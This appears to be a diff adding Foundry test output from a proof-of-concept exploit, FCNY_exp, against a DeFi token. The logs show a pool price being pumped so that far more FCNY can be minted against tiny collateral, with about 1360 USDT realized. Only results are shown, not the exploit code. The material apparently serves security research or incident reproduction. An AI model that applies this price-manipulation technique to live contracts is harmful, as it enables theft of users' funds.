@@ -1,0 +1,20 @@
+Compiling 20 files with Solc 0.8.38
+Solc 0.8.38 finished in 365.04ms
+Compiler run successful!
+
+Ran 2 tests for test/FCNY_exp.sol:FCNY_exp
+[PASS] testControl_NoPumpMintReverts() (gas: 1100552)
+[PASS] testExploit() (gas: 2818334)
+Logs:
+  FAIR collateral deposited  : 0.000088150027578242
+  maxMintable at honest spot : 0.000058696039365077
+  pool spot sqrtP before pump: 183715910888943493288103938882.0
+  pool spot sqrtP at pump    : 80000000000000000000.0
+  maxMintable at pumped spot : 315604477881852.084935485086729111
+  FCNY minted (net of fee)   : 628740.000000000000000000
+  FCNY total supply delta    : 630000.000000000000000000
+  USDT realized by this PoC  : 1360.577541027085732241
+
+Suite result: ok. 2 passed; 0 failed; 0 skipped; finished in 29.52ms (38.41ms CPU time)
+
+Ran 1 test suite in 29.76ms (29.52ms CPU time): 2 tests passed, 0 failed, 0 skipped (2 total tests)
